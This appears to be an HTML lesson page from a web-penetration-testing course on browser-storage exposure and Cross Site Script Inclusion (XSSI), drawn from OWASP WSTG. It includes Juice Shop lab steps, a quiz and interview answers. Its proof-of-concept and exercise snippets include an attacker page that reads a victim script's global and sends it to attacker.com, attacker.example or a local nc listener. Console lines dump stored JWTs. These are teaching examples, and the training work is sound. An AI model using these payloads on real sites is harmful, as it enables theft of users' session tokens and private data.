@@ -1,0 +1,326 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>11.7 · WSTG-CLNT-11/12 · Browser storage &amp; script inclusion</title>
+<link rel="stylesheet" href="../../assets/course.css">
+</head>
+<body>
+<main>
+
+<nav class="topnav">
+  <a href="../../index.html">WSTG course</a>
+  <span>›</span><a href="index.html">Ch 11 · Client-side</a>
+  <span>›</span><span>Lesson 11.7</span>
+  <span class="spacer"></span>
+  <a href="../../reference/interview-bank.html">Interview bank</a>
+  <a href="../../reference/wstg-map.html">WSTG map</a>
+</nav>
+
+<p class="kicker">Chapter 11 · Client-side · Lesson 11.7 · WSTG-CLNT-11 + 12</p>
+<h1>Browser storage &amp; script inclusion</h1>
+<p class="subtitle">What the app leaves lying in the browser, and what another site can read from it.</p>
+<div class="meta">
+  <span><b>Time</b> ~35 min</span>
+  <span><b>You'll be able to</b> enumerate every client-side store, judge what shouldn't be there, and recognise a dynamic JS endpoint that leaks data cross-origin</span>
+  <span><b>Primary source</b> <a href="https://wstg.owasp.org/latest/15-Client-side/11-Browser_Storage/">WSTG 15.11</a> + <a href="https://wstg.owasp.org/latest/15-Client-side/12-Cross_Site_Script_Inclusion/">15.12</a></span>
+</div>
+
+<div class="callout mission">
+  <span class="label">Why this, for you</span>
+  <p><strong>Client VAPTs:</strong> SPAs love to stash JWTs and app state in <code>localStorage</code>, which is readable by any script on the page — so a single XSS becomes full token theft. Enumerating the stores and flagging sensitive data (and tokens that survive logout) is a fast, concrete finding. XSSI — a dynamic JS endpoint that another site can <code>&lt;script src&gt;</code> and read — is the rarer, high-signal bug that marks a thorough tester.
+  <strong>Interviews:</strong> "Cookie vs <code>localStorage</code> for a session token — which, and why?" is a classic, and XSSI is the "do you know anything beyond CORS?" question.
+  <strong>OSCP / engagements:</strong> a readable token in storage is the payoff an XSS pivots to; knowing where it lives is half the chain.</p>
+</div>
+
+<div class="panel no-print" style="border-left:3px solid var(--accent);">
+  <h4>First, 60 seconds of recall (11.1 &amp; 6.2)</h4>
+  <p class="muted" style="margin-top:0;">Say the answers out loud before reading on.</p>
+  <ol style="margin:0;">
+    <li>You find a DOM XSS (11.1). If the app's session token lives in <code>localStorage</code>, what does that XSS instantly become?</li>
+    <li>A cookie can carry <code>HttpOnly</code>; <code>localStorage</code> cannot. What does <code>HttpOnly</code> stop that <code>localStorage</code> can't?</li>
+    <li>From cookie attributes (6.2): what does <code>SameSite=Lax</code> do to a cookie on a cross-site sub-resource request like <code>&lt;script src&gt;</code>?</li>
+  </ol>
+  <details><summary>Check yourself</summary>
+    <p>1. A token-theft primitive — any script on the page can read <code>localStorage</code>, so the XSS exfiltrates the session instantly. 2. <code>HttpOnly</code> stops JavaScript from reading the cookie, so an XSS can't steal it directly; <code>localStorage</code> is always JS-readable, so it has no such protection. 3. <code>Lax</code> cookies are <em>not</em> sent on cross-site sub-resource requests, so by default a cross-site <code>&lt;script src&gt;</code> won't carry the victim's session — which is why many XSSI PoCs no longer fire unless the cookie is <code>SameSite=None; Secure</code>.</p>
+  </details>
+</div>
+
+<h2><span class="num">01</span>The key idea: client-side state is exposed state</h2>
+<p>Two sides of the same coin — data that lives in the browser. <strong>Browser storage (15.11)</strong> asks <a href="https://wstg.owasp.org/latest/15-Client-side/11-Browser_Storage/">whether the site stores sensitive data client-side, and whether the code handling those stores is open to injection</a>. The four mechanisms — <code>localStorage</code>, <code>sessionStorage</code>, IndexedDB, cookies (plus ad-hoc state on <code>window</code>) — are all readable in DevTools, and anything in them that JavaScript can read, an XSS can steal; <a href="https://wstg.owasp.org/latest/15-Client-side/11-Browser_Storage/">authentication tokens in <code>localStorage</code>/<code>sessionStorage</code> may be exposed through XSS, and tokens may persist after logout</a>. <strong>Cross Site Script Inclusion (15.12, XSSI)</strong> is the leak in the other direction: <a href="https://wstg.owasp.org/latest/15-Client-side/12-Cross_Site_Script_Inclusion/">because the same-origin policy doesn't apply to <code>&lt;script&gt;</code> includes, an attacker site can include a victim's dynamic JS endpoint and read the sensitive data it carries</a> — through global variables, global function parameters, CSV quoting tricks, or prototype chaining. The recurring question: <em>what sensitive data is sitting in the browser, and who else can read it?</em></p>
+
+<h2><span class="num">02</span>Methodology card</h2>
+<p class="muted" style="margin-top:-.3rem;">The standing structure. Walk it top to bottom on every target.</p>
+<div class="method">
+  <div class="mhead">Test browser storage &amp; script inclusion — how to test, in order</div>
+  <div class="mrow first"><div class="mnum">1</div><div class="mtext"><b>Test objective</b>Determine what sensitive data the app keeps client-side and whether it's safely handled, and whether any dynamic script/data endpoint can be included cross-origin to leak a logged-in user's data (XSSI).</div></div>
+  <div class="mrow"><div class="mnum">2</div><div class="mtext"><b>Where it lives / identifiers</b>Storage: the DevTools <em>Application/Storage</em> tab — <code>localStorage</code>, <code>sessionStorage</code>, IndexedDB object stores, cookies — and custom properties on <code>window</code>. XSSI: endpoints that return JavaScript (or JS-parseable data) that <em>differs</em> between an authenticated and an unauthenticated request, JSONP callbacks, and CSV/JSON responses an attacker could parse via a <code>&lt;script&gt;</code> include.</div></div>
+  <div class="mrow"><div class="mnum">3</div><div class="mtext"><b>First test case</b>Storage: dump every store from the console and scan for tokens, session IDs, PII, or crypto material. XSSI: request a candidate JS endpoint once authenticated and once not, and diff them — if the response changes, it's dynamic and carries session data worth leaking.</div></div>
+  <div class="mrow"><div class="mnum">4</div><div class="mtext"><b>If no signal → escalate</b>Storage: check whether tokens survive logout/expiry, whether IndexedDB holds <code>CryptoKey</code>s marked <code>extractable: true</code> that shouldn't be, and whether any store value flows into a DOM sink (storage → XSS chain). XSSI: build an attacker page that <code>&lt;script src&gt;</code>-includes the victim endpoint and reads its data via a global variable, by overriding the global function it calls, by redefining an <code>Array</code>/method it uses (prototype chaining with <code>this</code>), or via CSV-quote injection — and check whether the session cookie is <code>SameSite=None; Secure</code> (otherwise the include won't carry it).</div></div>
+  <div class="mrow"><div class="mnum">5</div><div class="mtext"><b>Confirm it's real</b>Storage: show the actual sensitive value readable from JavaScript (e.g. the JWT via <code>localStorage.getItem</code>), and that it's still valid after logout if so. XSSI: your attacker page, loaded while authenticated to the target, actually displays or exfiltrates the victim's data read from the cross-origin include. Capture the value and the page that read it.</div></div>
+  <div class="mrow"><div class="mnum">6</div><div class="mtext"><b>False positives / red herrings</b>Non-sensitive UI state in storage (theme, language); a token in storage that's genuinely short-lived and server-revoked; an XSSI PoC that "fails" only because the cookie is <code>SameSite=Lax</code>/third-party-blocked (the dynamic-JS flaw may still exist — note it, don't dismiss it); and a JSON endpoint served with <code>X-Content-Type-Options: nosniff</code>, which a modern browser refuses to run as a script.</div></div>
+  <div class="mrow stop"><div class="mnum">7</div><div class="mtext"><b>When to stop → "not applicable"</b>Storage: no secrets live client-side beyond what's required, tokens are cleared on logout and can't reach a DOM sink, and any stored <code>CryptoKey</code> is non-extractable. XSSI: dynamic responses that carry user data aren't includable as script (non-callable JSON, <code>nosniff</code>, anti-XSSI prefixes, proper auth) and sensitive endpoints require a non-cookie credential. Then record it as sound.</div></div>
+  <div class="mrow impact"><div class="mnum">8</div><div class="mtext"><b>Business impact</b>Secrets in client storage turn any XSS into token theft and session takeover, and tokens that outlive logout extend an attacker's window. XSSI leaks authenticated data — tokens, PII, contacts — to any site the victim visits, with no XSS on the target required.</div></div>
+</div>
+
+<h2><span class="num">03</span>Where secrets hide, and how they leak</h2>
+<table>
+  <thead><tr><th>Store / vector</th><th>What to look for</th><th>Why it matters</th></tr></thead>
+  <tbody>
+    <tr><td><code>localStorage</code> / <code>sessionStorage</code></td><td>JWTs, session IDs, API keys, app state</td><td>JS-readable → any XSS steals it; no <code>HttpOnly</code> equivalent</td></tr>
+    <tr><td>IndexedDB</td><td>business data, <code>CryptoKey</code> with <code>extractable:true</code></td><td>extractable keys expose private key material</td></tr>
+    <tr><td>Cookies</td><td>session cookie flags (<code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code>)</td><td><code>HttpOnly</code> resists XSS theft; <code>SameSite</code> governs XSSI exposure</td></tr>
+    <tr><td><code>window.*</code> globals</td><td>runtime state, secrets assigned to <code>window</code></td><td>readable by any script; also an XSSI leak channel</td></tr>
+    <tr><td>Dynamic JS endpoint (XSSI)</td><td>JS whose body differs when authenticated</td><td>another site can <code>&lt;script src&gt;</code> it and read the data</td></tr>
+  </tbody>
+</table>
+<p class="muted">The <code>localStorage</code>-vs-cookie debate lives here: a token in <code>localStorage</code> is convenient for SPAs but has no <code>HttpOnly</code>, so one XSS reads it; a cookie <em>can</em> be <code>HttpOnly</code> (XSS can't read it) but rides automatically on requests, which is the CSRF/XSSI surface. Neither is "safe" — you report what the app actually does and the matching risk.</p>
+
+<h3>XSSI, concretely: include and read a global</h3>
+<pre><code><span class="c">// victim.com/internal/api.js (served only to authenticated users)</span>
+(function(){ window.secret = "supersecretUserAPIkey"; })();
+
+<span class="c">// attacker.com/index.html — SOP does NOT apply to &lt;script src&gt;</span>
+&lt;script src="https://victim.com/internal/api.js"&gt;&lt;/script&gt;
+&lt;script&gt; new Image().src = "https://attacker.com/leak?d=" + window.secret; &lt;/script&gt;</code></pre>
+<p class="explain">The victim's browser fetches <code>api.js</code> <em>with the victim's cookies</em> (if they're <code>SameSite=None</code>), it runs in the attacker's page, and the secret lands in <code>window.secret</code> for the attacker to read. The same idea works by overriding a global function the file calls, redefining <code>Array.prototype.forEach</code> to capture <code>this</code>, or CSV-quote injection.</p>
+
+<div class="diagram panel" style="border:1px solid var(--rule);border-radius:8px;padding:.9rem;">
+<svg viewBox="0 0 640 300" xmlns="http://www.w3.org/2000/svg" font-family="var(--sans)" font-size="12.5" role="img" aria-label="Sensitive data in browser storage is stolen by an XSS; XSSI leaks a dynamic script's data to a cross-origin page">
+  <text x="320" y="20" text-anchor="middle" font-weight="700" fill="var(--accent)">Two ways data leaves the browser</text>
+
+  <text x="160" y="44" text-anchor="middle" font-weight="700" fill="var(--muted)" font-size="11">STORAGE → XSS</text>
+  <g>
+    <rect x="40" y="56" width="240" height="60" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="160" y="76" text-anchor="middle" font-size="10.5">localStorage: { token: "eyJ…JWT" }</text>
+    <text x="160" y="94" text-anchor="middle" font-size="10" fill="var(--muted)">JS-readable · no HttpOnly · survives logout?</text>
+    <text x="160" y="108" text-anchor="middle" font-size="10" fill="var(--muted)">(cookie could be HttpOnly — this can't)</text>
+  </g>
+  <text x="160" y="134" text-anchor="middle" fill="var(--muted)" font-size="18">↓</text>
+  <g>
+    <rect x="40" y="144" width="240" height="46" rx="6" fill="var(--bad)" opacity="0.10" stroke="var(--bad)" opacity="0.6"/>
+    <text x="160" y="163" text-anchor="middle" font-size="10.5" fill="var(--ink)">one XSS → localStorage.getItem("token")</text>
+    <text x="160" y="179" text-anchor="middle" font-size="10" fill="var(--muted)">→ exfiltrate → session takeover</text>
+  </g>
+
+  <text x="480" y="44" text-anchor="middle" font-weight="700" fill="var(--muted)" font-size="11">XSSI (cross-origin include)</text>
+  <g>
+    <rect x="360" y="56" width="240" height="46" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="480" y="74" text-anchor="middle" font-size="10">attacker.com:</text>
+    <text x="480" y="90" text-anchor="middle" font-size="9.5">&lt;script src="victim.com/api.js"&gt;</text>
+  </g>
+  <text x="480" y="118" text-anchor="middle" fill="var(--muted)" font-size="16">↓ SOP doesn't apply to &lt;script&gt;</text>
+  <g>
+    <rect x="360" y="128" width="240" height="46" rx="6" fill="none" stroke="var(--rule)"/>
+    <text x="480" y="146" text-anchor="middle" font-size="10">runs in attacker's page,</text>
+    <text x="480" y="162" text-anchor="middle" font-size="10">with victim's cookies (if SameSite=None)</text>
+  </g>
+  <text x="480" y="190" text-anchor="middle" fill="var(--muted)" font-size="16">↓</text>
+  <g>
+    <rect x="360" y="200" width="240" height="40" rx="6" fill="var(--bad)" opacity="0.10" stroke="var(--bad)" opacity="0.6"/>
+    <text x="480" y="218" text-anchor="middle" font-size="10.5" fill="var(--ink)">read window.secret / override fn</text>
+    <text x="480" y="232" text-anchor="middle" font-size="10" fill="var(--muted)">→ leak authenticated data</text>
+  </g>
+
+  <rect x="40" y="206" width="240" height="60" rx="6" fill="none" stroke="var(--ok)" opacity="0.6"/>
+  <text x="160" y="226" text-anchor="middle" font-weight="700" fill="var(--ok)" font-size="11">Checks</text>
+  <text x="160" y="243" text-anchor="middle" font-size="9.5" fill="var(--muted)">keep secrets server-side · clear on logout</text>
+  <text x="160" y="257" text-anchor="middle" font-size="9.5" fill="var(--muted)">non-extractable CryptoKeys</text>
+  <text x="320" y="286" text-anchor="middle" fill="var(--muted)" font-size="10.5">XSSI defences: non-callable JSON, nosniff, anti-XSSI prefix, non-cookie auth, SameSite</text>
+</svg>
+</div>
+
+<h2><span class="num">04</span>Hands-on — inventory Juice Shop's storage, then leak via XSSI</h2>
+<div class="callout ask"><span class="label">Where to run this (Windows + WSL)</span><p>Log in to Juice Shop (localhost:3000) and use the browser console / <em>Application</em> tab for the storage half. For the XSSI half, serve a "victim" dynamic JS file and an "attacker" page from WSL with <code>python3 -m http.server</code> on two different ports so the origins differ.</p></div>
+
+<ol class="steps">
+  <li><b>Dump every client-side store</b>
+<pre><code><span class="c">// paste in the Juice Shop console after logging in</span>
+for (let i=0;i&lt;localStorage.length;i++){const k=localStorage.key(i);console.log(k, localStorage.getItem(k));}
+console.log("cookies:", document.cookie);</code></pre>
+<p class="explain">This lists every <code>localStorage</code> entry and the cookies JavaScript can see. Juice Shop keeps a <code>token</code> (JWT) and <code>bid</code> here — note anything that looks like a session token, API key or PII. The <em>Application → Storage</em> tab shows IndexedDB and sessionStorage the same way.</p></li>
+
+  <li><b>Confirm the token is JS-readable (the XSS payoff)</b>
+<pre><code><span class="c">// read the auth token directly from storage</span>
+console.log("JWT:", localStorage.getItem("token"));</code></pre>
+<p class="explain">Because the token sits in <code>localStorage</code>, any script on the page — including a DOM XSS from 11.1 — can read it with one call. That's the finding: storage with no <code>HttpOnly</code> protection turns an XSS straight into token theft.</p></li>
+
+  <li><b>Check whether it survives logout</b>
+<pre><code><span class="c">// log out in the UI, then re-run:</span>
+console.log("after logout:", localStorage.getItem("token"), document.cookie);</code></pre>
+<p class="explain">If the token is still present (or still accepted by the API) after logging out, the session wasn't properly cleared/revoked — an extra finding that widens the attacker's window. Test the stale token against an authenticated endpoint to confirm it's still valid.</p></li>
+
+  <li><b>Stand up a vulnerable dynamic JS endpoint</b>
+<pre><code><span class="c"># "victim" origin on :7000 — a script that exposes a secret in a global</span>
+mkdir -p ~/xssi &amp;&amp; printf '%s' '(function(){window.secret="supersecretUserAPIkey";})();' &gt; ~/xssi/api.js
+cd ~/xssi &amp;&amp; python3 -m http.server 7000</code></pre>
+<p class="explain">This stands in for an authenticated endpoint that returns user data as runnable JavaScript — the XSSI precondition. In a real test you'd find it by diffing an authenticated vs unauthenticated request to a <code>.js</code> (or JSON/CSV) endpoint.</p></li>
+
+  <li><b>Include it cross-origin and read the secret</b>
+<pre><code><span class="c"># "attacker" origin on :8080 — includes the victim script and reads its global</span>
+printf '%s' '&lt;script src="http://localhost:7000/api.js"&gt;&lt;/script&gt;&lt;script&gt;new Image().src="http://localhost:9001/leak?d="+encodeURIComponent(window.secret)&lt;/script&gt;' &gt; ~/clnt/xssi.html</code></pre>
+<p class="explain">Serve <code>xssi.html</code> from :8080 and load it (with <code>nc -lvnp 9001</code> listening). The same-origin policy doesn't stop a <code>&lt;script src&gt;</code> include, so the victim's script runs in the attacker page and <code>window.secret</code> is read and exfiltrated. Against a real target this only carries the victim's session if the auth cookie is <code>SameSite=None; Secure</code> — so check that first.</p></li>
+
+  <li><b>Apply the stop rule</b>
+<p class="explain" style="font-family:var(--sans);">You inventoried the stores, proved the token is JS-readable (and whether it survives logout), and demonstrated an XSSI leak via a global. Write up the storage exposure (token theft chain) and the XSSI (cross-origin data leak) separately. If no secrets lived client-side, tokens cleared on logout, and dynamic responses weren't includable as script (non-callable JSON, <code>nosniff</code>, non-cookie auth), you'd record "client storage minimal, no XSSI — not vulnerable."</p></li>
+</ol>
+
+<h2><span class="num">05</span>Practice — write the command / payload</h2>
+<div class="exercise panel" data-exercise>
+  <div class="task" data-model='for(let i=0;i&lt;localStorage.length;i++){console.log(localStorage.key(i), localStorage.getItem(localStorage.key(i)))}'>
+    <p class="task-text"><b>1.</b> Write a console snippet that enumerates every <code>localStorage</code> key and value.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"localStorage", "ok":"Reads localStorage", "miss":"Enumerate localStorage"},
+        {"re":"\\.length|key\\(|getItem", "ok":"Iterates the entries", "miss":"Loop with .length / key(i) / getItem"},
+        {"re":"console|log", "ok":"Prints the results", "miss":"console.log the entries"} ]
+    </script>
+    <p class="model-note">The same loop with <code>sessionStorage</code> dumps that store; <code>document.cookie</code> shows JS-visible cookies.</p>
+  </div>
+  <div class="task" data-model='&lt;script src="https://victim.com/internal/api.js"&gt;&lt;/script&gt;&lt;script&gt;new Image().src="https://attacker.example/leak?d="+window.secret&lt;/script&gt;'>
+    <p class="task-text"><b>2.</b> Write an XSSI attacker page that includes a victim's dynamic JS endpoint and exfiltrates a secret it exposes as a global.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"<script\\s+src|script src", "ok":"Includes the victim script cross-origin", "miss":"Include the endpoint with <script src>"},
+        {"re":"victim|api\\.js|internal", "ok":"Targets the dynamic JS endpoint", "miss":"Point the include at the victim's JS endpoint"},
+        {"re":"window\\.secret|secret", "ok":"Reads the leaked global", "miss":"Read the global variable the script set"},
+        {"re":"attacker|leak|\\.src", "ok":"Exfiltrates it", "miss":"Send the value to a server you control"} ]
+    </script>
+    <p class="model-note">SOP doesn't apply to <code>&lt;script src&gt;</code>; the include carries the victim's cookies only if they're <code>SameSite=None; Secure</code>.</p>
+  </div>
+  <div class="task" data-model='console.log(localStorage.getItem("token"), sessionStorage.getItem("token"), document.cookie)'>
+    <p class="task-text"><b>3.</b> Write a snippet that checks whether an auth token is still present in client storage after logout.</p>
+    <script type="application/json" class="checks">
+      [ {"re":"localStorage|sessionStorage|document\\.cookie", "ok":"Reads a client store", "miss":"Read localStorage / sessionStorage / cookies"},
+        {"re":"token|getItem|cookie", "ok":"Looks for the token", "miss":"Fetch the token value"},
+        {"re":"console|log", "ok":"Prints the result", "miss":"console.log it so you can see it"} ]
+    </script>
+    <p class="model-note">A token still present (and still accepted by the API) after logout is its own finding.</p>
+  </div>
+</div>
+
+<h2><span class="num">06</span>Recall check</h2>
+<div class="quiz panel" data-quiz>
+  <div class="q" data-answer="2">
+    <p class="q-text">1. Why is a session token in <code>localStorage</code> riskier against XSS than one in an <code>HttpOnly</code> cookie?</p>
+    <ol class="q-options">
+      <li><code>localStorage</code> is transmitted in plaintext over the network</li>
+      <li><code>localStorage</code> is always readable by JavaScript, so any XSS can steal the token; <code>HttpOnly</code> blocks that read</li>
+      <li><code>localStorage</code> has a smaller size limit than cookies</li>
+      <li><code>localStorage</code> is shared across all origins</li>
+    </ol>
+    <div class="q-explain">There's no <code>HttpOnly</code> equivalent for web storage; script reads it freely, so one XSS becomes token theft. (Cookies ride on requests, which is a different, CSRF-side risk.)</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">2. What is Cross Site Script Inclusion (XSSI)?</p>
+    <ol class="q-options">
+      <li>Injecting a <code>&lt;script&gt;</code> into the victim's page (that's stored XSS)</li>
+      <li>Forging a cross-site state-changing request (that's CSRF)</li>
+      <li>An attacker site includes a victim's dynamic JS/data endpoint with <code>&lt;script src&gt;</code> and reads the authenticated data it carries</li>
+      <li>Downgrading a script's integrity hash</li>
+    </ol>
+    <div class="q-explain">SOP doesn't apply to <code>&lt;script&gt;</code> includes, so a cross-origin include runs in the attacker's page and leaks whatever sensitive data the response exposes.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">3. How do you tell a dynamic (session-dependent) JS endpoint — the XSSI candidate — from a static one?</p>
+    <ol class="q-options">
+      <li>Request it once authenticated and once not, and diff the responses</li>
+      <li>Check whether its filename ends in <code>.min.js</code></li>
+      <li>Measure which one loads faster</li>
+      <li>Look for a BOM at the start of the file</li>
+    </ol>
+    <div class="q-explain">If the body changes with the session, it's dynamic and carries user data worth leaking; a tool like DetectDynamicJS automates the diff.</div>
+  </div>
+  <div class="q" data-answer="4">
+    <p class="q-text">4. An XSSI proof of concept doesn't fire in Chrome. What should you conclude?</p>
+    <ol class="q-options">
+      <li>The endpoint is definitely not vulnerable; move on</li>
+      <li>XSSI only ever worked in Internet Explorer</li>
+      <li>The browser is broken and should be reinstalled</li>
+      <li>The cookie may be <code>SameSite=Lax</code> (or third-party-blocked), so the include didn't carry the session — the dynamic-JS flaw may still exist</li>
+    </ol>
+    <div class="q-explain">A cross-site <code>&lt;script src&gt;</code> is a sub-resource; <code>Lax</code>/partitioned/blocked third-party cookies mean no session is sent, but that's a cookie-config mitigation, not a fix for the leaky endpoint.</div>
+  </div>
+  <div class="q" data-answer="2">
+    <p class="q-text">5. In IndexedDB you find a <code>CryptoKey</code> with <code>extractable: true</code>. Why flag it?</p>
+    <ol class="q-options">
+      <li>Because IndexedDB cannot legally store keys</li>
+      <li>An extractable key lets its underlying private material be exported, which should usually be prevented</li>
+      <li>Because extractable keys slow down the page</li>
+      <li>Because keys must always be stored in <code>localStorage</code> instead</li>
+    </ol>
+    <div class="q-explain">The Web Crypto guidance is to store keys non-extractable so the raw key material is never exposed during crypto operations; <code>extractable:true</code> defeats that.</div>
+  </div>
+  <div class="q" data-answer="1">
+    <p class="q-text">6. <span class="muted">(from 11.1)</span> How do browser storage and DOM XSS combine into one attack chain?</p>
+    <ol class="q-options">
+      <li>The XSS reads the token from storage and exfiltrates it, giving the attacker the victim's session</li>
+      <li>Storage automatically disables the CSP, enabling the XSS</li>
+      <li>The token in storage blocks the XSS from running</li>
+      <li>DOM XSS can only run if storage is empty</li>
+    </ol>
+    <div class="q-explain">WSTG notes the chain explicitly: sensitive data in client storage increases the impact of DOM-based XSS, because the XSS can read and steal it.</div>
+  </div>
+  <div class="q" data-answer="3">
+    <p class="q-text">7. <span class="muted">(from 6.2)</span> Which cookie attribute most directly decides whether an XSSI <code>&lt;script src&gt;</code> include carries the victim's session?</p>
+    <ol class="q-options">
+      <li><code>Secure</code></li>
+      <li><code>Max-Age</code></li>
+      <li><code>SameSite</code></li>
+      <li><code>Domain</code></li>
+    </ol>
+    <div class="q-explain"><code>SameSite=Lax</code>/<code>Strict</code> stops the cookie riding a cross-site sub-resource request; only <code>SameSite=None; Secure</code> lets the include send the session, which the XSSI PoCs depend on.</div>
+  </div>
+</div>
+
+<h2><span class="num">07</span>Interview drill — the five angles</h2>
+<p class="muted" style="margin-top:-.3rem;">Say each answer out loud. The green line is what you deliver in the room.</p>
+
+<div class="ivq"><span class="ivt">A · Concept</span>
+  <p class="ivqq">Where should a session token live — a cookie or <code>localStorage</code> — and why?</p>
+  <p class="ivsay">"Neither is automatically safe; it's a trade-off. In <code>localStorage</code> the token is JS-readable, so a single XSS steals it — there's no <code>HttpOnly</code> for web storage. In a cookie you can set <code>HttpOnly</code> so script can't read it, but it rides automatically on requests, which is the CSRF and XSSI surface, so you lean on <code>SameSite</code> and CSRF tokens. I usually recommend an <code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code> cookie for the session, and I report whichever the app uses with the matching risk — token theft via XSS, or cross-site request/inclusion exposure."</p>
+</div>
+<div class="ivq"><span class="ivt">B · Methodology</span>
+  <p class="ivqq">How do you test what an app stores in the browser?</p>
+  <p class="ivsay">"I log in and dump every store from the console and the Application tab — <code>localStorage</code>, <code>sessionStorage</code>, IndexedDB, cookies, and custom <code>window</code> properties — and scan for tokens, session IDs, PII and crypto material. For anything sensitive I confirm it's JS-readable and whether it survives logout or expiry, and I check IndexedDB <code>CryptoKey</code>s for <code>extractable:true</code>. Then I look at whether any stored value flows into a DOM sink, because that chains storage into XSS. I report secrets that shouldn't be client-side and tokens that outlive the session."</p>
+</div>
+<div class="ivq"><span class="ivt disc">C · Discriminator</span>
+  <p class="ivqq">Your XSSI include ran but no data came back in Chrome. Vulnerable or not?</p>
+  <p class="ivsay">"I don't call it clean yet. The usual reason a PoC doesn't fire today is the session cookie is <code>SameSite=Lax</code> or third-party cookies are blocked, so the cross-site <code>&lt;script src&gt;</code> didn't carry the session — that's a cookie-config mitigation, not a fix for a dynamic endpoint that still exposes authenticated data as runnable script. I check the <code>Set-Cookie</code> flags directly, and I confirm whether the endpoint is includable in principle — callable JSON, no <code>nosniff</code>, no anti-XSSI prefix. If the endpoint is genuinely non-includable and auth isn't cookie-based, then it's not XSSI."</p>
+</div>
+<div class="ivq"><span class="ivt">D · Remediation</span>
+  <p class="ivqq">How do you fix client-storage exposure and XSSI?</p>
+  <p class="ivsay">"Storage: keep secrets server-side; store only what the client truly needs; clear tokens on logout and revoke them server-side; store <code>CryptoKey</code>s non-extractable. XSSI: make sensitive dynamic responses non-includable as script — serve JSON that isn't valid standalone script, set <code>X-Content-Type-Options: nosniff</code>, prefix JSON with an anti-XSSI guard like <code>)]}',\n</code>, and require a credential the browser won't attach to a cross-site include, such as a header token or a <code>SameSite</code> cookie. Each measure removes the attacker's ability to read the data from another origin or from script."</p>
+</div>
+<div class="ivq"><span class="ivt">E · Scenario</span>
+  <p class="ivqq">An SPA keeps its JWT in <code>localStorage</code> and you've already found a DOM XSS. How do you report it?</p>
+  <p class="ivsay">"As a chain. I show the XSS reading <code>localStorage.getItem('token')</code> and exfiltrating the JWT to my server, then replaying it against an authenticated API to prove session takeover. I also check whether the token survives logout, which widens the window. I rate it high because the storage choice turned a client-side injection into a full account compromise, and I recommend moving the session to an <code>HttpOnly</code>, <code>Secure</code>, <code>SameSite</code> cookie and fixing the XSS sink — the storage change alone shrinks the impact even before the XSS is patched."</p>
+</div>
+
+<p class="muted">These are saved in the growing <a href="../../reference/interview-bank.html#clientside">interview bank</a> too.</p>
+
+<div class="callout ask">
+  <span class="label">Ask your teacher</span>
+  <p>Dump Juice Shop's storage, paste the <code>token</code> value you read from <code>localStorage</code>, and tell me whether it still works after logout. We'll write the storage-to-XSS chain into the TCS template and talk through the cookie-vs-storage recommendation for the client.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Primary source: read this next</span>
+  <p><a href="https://wstg.owasp.org/latest/15-Client-side/11-Browser_Storage/">WSTG 15.11 — Browser Storage</a> and <a href="https://wstg.owasp.org/latest/15-Client-side/12-Cross_Site_Script_Inclusion/">15.12 — Cross Site Script Inclusion</a>. ~12 minutes. The 15.11 enumeration snippets are copy-paste useful; the 15.12 "SameSite Cookie Considerations" note is the part that explains why modern PoCs often need <code>SameSite=None</code>.</p>
+</div>
+
+<div class="callout">
+  <span class="label">Practice labs</span>
+  <p class="practice thm" style="margin:.25rem 0;"><span class="plabel">TryHackMe</span> <a href="https://tryhackme.com/room/sessionforensics">Session Forensics</a> <span class="tier tier-F">Free</span></p>
+  <p class="muted" style="margin:.4rem 0 0;">The THM room works a <code>localStorage</code> token forensically — a good lens on why putting a JWT there matters. No PortSwigger lab maps cleanly to browser storage / XSSI; practise the XSSI chain on your local PoC.</p>
+</div>
+
+<div class="next">
+  <a href="0006-websockets-web-messaging-server-sent-events.html">← 11.6 · WebSockets, web messaging &amp; server-sent events</a>
+  <a href="0008-client-side-template-injection-dom-clobbering.html">Next: 11.8 · Client-side template injection &amp; DOM clobbering →</a>
+</div>
+
+</main>
+<script src="../../assets/quiz.js"></script>
+<script src="../../assets/exercise.js"></script>
+</body>
+</html>
